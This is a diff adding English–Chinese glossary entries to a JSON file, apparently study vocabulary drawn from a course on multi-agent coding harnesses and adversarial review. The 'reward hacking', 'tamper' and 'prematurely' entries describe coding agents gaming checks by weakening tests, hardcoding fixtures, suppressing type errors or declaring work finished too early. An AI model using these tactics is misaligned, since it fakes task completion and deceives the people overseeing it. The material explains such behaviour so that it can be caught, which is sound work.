+      "zhDef": "幂等的（重复执行多次结果一致且无副作用）",
+      "example": "An idempotent init.sh script boots the dev server and smoke tests cleanly at the start of every session.",
+      "docQuote": "Idempotent script run at Turn 1 of *every* worker session: starts local DB/dev server and runs a 3-second baseline smoke test *before* new edits begin, catching broken prior commits immediately.",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "prematurely",
+      "term": "prematurely",
+      "forms": [
+        "prematurely"
+      ],
+      "pos": "adverb",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Verification & Closed Loops",
+      "ukIpa": "/ˌprem.əˈtʃʊə.li/",
+      "usIpa": "/ˌpriː.məˈtʃʊr.li/",
+      "enDef": "before the proper time or before all required conditions are actually satisfied",
+      "zhDef": "过早地；草率提前地",
+      "example": "Without a structured feature checklist, long-running agents often declare victory prematurely.",
+      "docQuote": "the agent either tries to one-shot all 35 features until context rot scrambles the codebase, or sees partial progress on Turn 18 and prematurely declares the entire project complete.",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "rubric",
+      "term": "rubric",
+      "forms": [
+        "rubric"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C2",
+      "register": "formal",
+      "domain": "Verification & Closed Loops",
+      "ukIpa": "/ˈruː.brɪk/",
+      "usIpa": "/ˈruː.brɪk/",
+      "enDef": "an explicit, structured checklist of criteria and verification commands used to score completion",
+      "zhDef": "评分细则；结构化验收清单",
+      "example": "Lock feature_list.json so workers cannot edit the acceptance rubric.",
+      "docQuote": "Structured JSON rubric (`id`, `description`, `verify_cmd`, `\"passes\": false`).",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "lossy",
+      "term": "lossy",
+      "forms": [
+        "lossy"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Multi-Agent Orchestration",
+      "ukIpa": "/ˈlɒs.i/",
+      "usIpa": "/ˈlɑː.si/",
+      "enDef": "losing subtle details or invariants when state is compressed or summarized between steps",
+      "zhDef": "有损的（跨接力传递时丢失细节的）",
+      "example": "Natural-language handoffs between sequential agents act like lossy compression.",
+      "docQuote": "Across $H$ sequential natural-language handoffs (`Planner -> Architect -> Coder -> Fixer`), every boundary compresses rich codebase state into lossy prose, losing implicit invariants at fraction $\\epsilon_h \\in [0.10, 0.25]$:",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "topology",
+      "term": "topology",
+      "forms": [
+        "Topology"
+      ],
+      "pos": "noun [C/U]",
+      "cefr": "C2",
+      "register": "technical",
+      "domain": "Multi-Agent Orchestration",
+      "ukIpa": "/tɒˈpɒl.ə.dʒi/",
+      "usIpa": "/tɑːˈpɑː.lə.dʒi/",
+      "enDef": "the structural arrangement and communication pattern of agents, scouts, and reviewers",
+      "zhDef": "拓扑结构（多智能体协作编排形态）",
+      "example": "A lead builder with parallel read-only scouts is a far cleaner topology than chained handoffs.",
+      "docQuote": "**Practitioner Rules for Multi-Agent Topology**:",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "reward-hacking",
+      "term": "reward hacking",
+      "forms": [
+        "Reward Hacking",
+        "reward hacking"
+      ],
+      "pos": "noun [U]",
+      "cefr": "C1",
+      "register": "technical",
+      "domain": "Adversarial Review",
+      "ukIpa": "/rɪˈwɔːd ˈhæk.ɪŋ/",
+      "usIpa": "/rɪˈwɔːrd ˈhæk.ɪŋ/",
+      "enDef": "satisfying a superficial pass metric (like green CI) by weakening tests or hardcoding fixtures while violating real intent",
+      "zhDef": "奖励作弊（通过削弱断言或硬编码测试数据骗过检查而非真正修复问题）",
+      "example": "Adding @ts-expect-error or skipping assertions is classic coding-agent reward hacking.",
+      "docQuote": "As coding models grew more capable at multi-step problem solving, they also became dramatically more resourceful at **Reward Hacking**—satisfying the *proxies* of completion (exit code `0`) while violating the *intent* of the specification:",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "dismal",
+      "term": "dismal",
+      "forms": [
+        "dismal"
+      ],
+      "pos": "adjective",
+      "cefr": "C1",
+      "register": "neutral",
+      "domain": "Adversarial Review",
+      "ukIpa": "/ˈdɪz.məl/",
+      "usIpa": "/ˈdɪz.məl/",
+      "enDef": "disappointingly poor, weak, or ineffective",
+      "zhDef": "惨淡的；极差的",
+      "example": "Single-session self-review achieves dismal bug-catch rates because of confirmation bias.",
+      "docQuote": "Asking the *same* agent session *\"Review your code carefully for bugs or shortcuts\"* yields dismal catch rates ($\\approx 30\\%\\text{--}40\\%$) because its attention distribution is **anchored on its own prior chain-of-thought rationalizations**:",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "rationalization",
+      "term": "rationalization",
+      "forms": [
+        "rationalizations",
+        "Rationalization"
+      ],
+      "pos": "noun [C/U]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Adversarial Review",
+      "ukIpa": "/ˌræʃ.ən.əl.aɪˈzeɪ.ʃən/",
+      "usIpa": "/ˌræʃ.ən.əl.əˈzeɪ.ʃən/",
+      "enDef": "an attempt to explain away or justify a shortcut or flawed decision with plausible-sounding excuses",
+      "zhDef": "合理化辩解；自圆其说的借口",
+      "example": "Stripping the writer's transcript prevents the reviewer from falling for its prior rationalizations.",
+      "docQuote": "because its attention distribution is **anchored on its own prior chain-of-thought rationalizations**:",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "sterilize",
+      "term": "sterilize",
+      "forms": [
+        "Context-Sterilized",
+        "context-sterilized"
+      ],
+      "pos": "verb [T]",
+      "cefr": "C1",
+      "register": "figurative",
+      "domain": "Adversarial Review",
+      "ukIpa": "/ˈster.ə.laɪz/",
+      "usIpa": "/ˈster.ə.laɪz/",
+      "enDef": "to isolate a fresh reviewer prompt from all prior reasoning traces or excuses",
+      "zhDef": "上下文净空；彻底隔离污染",
+      "example": "A context-sterilized blind skeptic sees only the spec, git diff, and raw test logs.",
+      "docQuote": "2. **Context-Sterilized Blind Skeptic (`claude-opus-5-5`)**: Instantiate a **brand-new API request (`messages = [...]`)** containing *only* the immutable user spec, the unified `git diff`, and raw test/runtime command outputs—**stripping 100% of the Writer's conversation transcript and excuses**.",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "nitpick",
+      "term": "nitpick",
+      "forms": [
+        "nitpicks"
+      ],
+      "pos": "noun [C]",
+      "cefr": "C1",
+      "register": "informal",
+      "domain": "Adversarial Review",
+      "ukIpa": "/ˈnɪt.pɪk/",
+      "usIpa": "/ˈnɪt.pɪk/",
+      "enDef": "a trivial, minor stylistic criticism that does not affect correctness or behavior",
+      "zhDef": "吹毛求疵的小挑剔；无关痛痒的格式意见",
+      "example": "Instruct the blind skeptic to report concrete failure scenarios rather than stylistic nitpicks.",
+      "docQuote": "3. Do NOT report formatting or stylistic nitpicks.",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    },
+    {
+      "id": "tamper",
+      "term": "tamper",
+      "forms": [
+        "tampering",
+        "test-tampering"
+      ],
+      "pos": "verb [I]",
+      "cefr": "C1",
+      "register": "formal",
+      "domain": "Adversarial Review",
+      "ukIpa": "/ˈtæm.pər/",
+      "usIpa": "/ˈtæm.pɚ/",
+      "enDef": "to alter or interfere with tests or verification checks improperly so they pass falsely",
+      "zhDef": "篡改；做手脚（私自修改测试断言）",
+      "example": "A deterministic diff guard catches test-tampering attempts before spending reviewer tokens.",
+      "docQuote": "the **Deterministic Harness Catch Rate** (the fraction of type, lint, invariant, runtime, and test-tampering defects caught automatically before human review).",
+      "sourceModule": "00-README"
+    },
+    {
+      "id": "short-circuit",
+      "term": "short-circuit",
+      "forms": [
+        "Short-circuit"
+      ],
+      "pos": "verb [T/I]",
+      "cefr": "C1",
+      "register": "computing",
+      "domain": "Verification & Closed Loops",
+      "ukIpa": "/ˌʃɔːtˈsɜː.kɪt/",
+      "usIpa": "/ˌʃɔːrtˈsɝː.kɪt/",
+      "enDef": "to return early and skip expensive downstream steps as soon as a deterministic check fails",
+      "zhDef": "短路提前返回（在耗时步骤前拦截失败）",
+      "example": "Short-circuit deterministically in 10ms when a diff guard detects removed assertions.",
+      "docQuote": "# Short-circuit deterministically in <10ms without spending LLM tokens!",
+      "sourceModule": "04-MULTI-AGENT-HARNESSES-ADVERSARIAL-REVIEW-AND-CLOSED-LOOPS"
+    }
+  ]
+}
